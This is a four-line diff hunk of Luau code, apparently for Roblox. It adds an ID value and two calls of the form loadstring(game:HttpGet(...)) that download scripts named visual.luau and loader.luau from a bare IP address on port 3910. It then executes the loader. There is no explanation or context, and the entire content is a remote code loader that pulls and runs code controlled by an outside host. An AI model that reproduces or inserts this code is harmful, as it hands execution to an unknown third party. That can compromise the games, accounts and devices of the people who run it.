@@ -1,0 +1,4 @@
+ID="d6aee38b-22ce-4fde-bf83-20a383ba5676";
+RUN_AFTER=loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/visual.luau"));
+
+loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))()
